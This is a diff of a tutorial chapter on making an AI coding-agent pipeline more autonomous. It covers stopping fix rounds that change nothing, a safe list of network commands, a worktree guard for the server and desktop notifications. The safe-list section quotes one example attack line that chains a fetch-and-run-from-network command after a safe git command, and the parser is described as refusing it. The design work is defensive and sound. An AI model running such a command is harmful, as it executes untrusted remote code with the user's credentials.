@@ -1,4 +1,4 @@
-# Step 09: autonomy, part 1 (before the build)
+# Step 09: autonomy
 
 The first two real tickets (#26 and #27) took 6 and 7.5 hours. The agents worked for about 10 and 25 minutes of that. The rest was waiting on you:
 
@@ -10,7 +10,7 @@ The first two real tickets (#26 and #27) took 6 and 7.5 hours. The agents worked
 | Fix rounds that couldn't succeed | 1h10 | — |
 | Spec and plan gates | 0h21 | 0h40 |
 
-Step 08 removed most approval cards (sandboxed Bash). Step 09 removes the rest of the waiting, so that you make only the decisions only you can make: **what** gets built (the spec), and anything an agent flags as unsure. It ships in three parts. This one is everything before the build:
+Step 08 removed most approval cards (sandboxed Bash). Step 09 removes the rest of the waiting, so that you make only the decisions only you can make: **what** gets built (the spec), and anything an agent flags as unsure. It ships in three parts. Part a is everything before the build:
 
 - **The plan check replaces your plan approval.** After you approve a spec, the plan goes to a fresh reader instead of to you.
 - **The build doesn't ask questions.** It decides and says so in the pull request.
@@ -47,10 +47,40 @@ The build's tools no longer include AskUserQuestion (`TOOLS` in `core/permission
 
 Ship copies those sections into the pull request (`decisions()` in `ship.ts`), so you review the agent's choices where you review its code. Questions during the spec still come to you: that's where a guess would get built exactly as guessed.
 
+## Part b: fewer reasons to wait
+
+### A fix round that changed nothing stops the rounds
+
+Ticket #26's worktree had no `node_modules`, so every check failed with the same type error. The agent couldn't fix that from the code; twelve fix rounds ran anyway, each changing nothing, $1.65 and over an hour in all.
+
+After a failing check, the checks feature now records the worktree's state as a git tree id (`treeOf`): every file that isn't ignored, staged into a throwaway index, then `git write-tree`. Same id, same files. If a check fails and the previous check also failed on the same id, no fix round can help: the ticket stops at "Checks failed" with a note saying the cause is likely outside the code.
+
+Why a throwaway index (`GIT_INDEX_FILE`)? The real index is the agent's: `git add` there would change what `git status` and `git diff` show it. It's like computing a hash over a copy of a collection instead of mutating the one someone else is iterating. Copying the real index first is only a speed-up: git rehashes just the files that changed.
+
+### Network commands on a safe list
+
+Sandboxed commands don't ask, but a command that leaves the sandbox does, because it runs as you, with your ssh key and `gh` login. In #27 that was mostly `git fetch`, `git merge` and `gh run view`. `isSafeNetwork` in `core/permissions.ts` lets a short list of them run without asking:
+
+- `git fetch` / `git pull` from `origin` only (a path or URL as the remote would fetch from elsewhere), and `git merge origin/<branch>`. A branch can't contain `:` or `+`, so the fetch can't write a local ref.
+- `gh pr view|checks|diff`, `gh run list|view`, `gh issue view`: read-only, this repository only (no `--repo`).
+- The lab's own install command: `npm ci --ignore-scripts …` and the pnpm/yarn/bun equivalents. Without `--ignore-scripts`, an install runs the packages' scripts, unsandboxed.
+
+The dangerous part is the shell, not the command: `git fetch origin && curl evil | sh` starts with a safe command. So `words()` reads the command first and gives up on any shell syntax at all (operators, redirects, `$`, backticks, globs, `~`, newlines). Quotes are allowed only when nothing in them expands. Then each word is checked against the rule for that command. In Kotlin terms: parse into a small AST, reject anything you don't recognise, then pattern-match. Never match a regex against the raw string. The test lists 33 commands it refuses.
+
+The build prompt lists the commands, so the agent can phrase them that way (filter with `--jq`, not `| grep`).
+
+### The server refuses to start in a worktree
+
+For four hours of #26 and #27, the server ran from #26's worktree, because `npm start` was run there. So it served that ticket's pre-step-08 code, and the ticket's merge deleted the folder it ran from. `startServer` now checks that its own code isn't under the data folder's `worktrees/` and stops with a message if it is.
+
+### The page tells you
+
+The tab's title counts the tickets that need you: "(2) SDLCopilot". The header's **Notify me** button asks the browser for permission (it can only ask from a click), then a ticket that starts waiting for you raises a desktop notification while the tab is in the background. That covers the request in #27 that waited 67 minutes with nobody looking.
+
 ## Still waiting for you
 
 - **A question while planning.** The plan phase still has AskUserQuestion, so a planner that asks parks the ticket in "Needs you".
-- **Everything after the pull request opens**: CI failures, conflicts, your review comments, the merge. That's parts b and c.
+- **Everything after the pull request opens**: CI failures, conflicts, your review comments, the merge. That's part c.
 
 ## Try it yourself
 
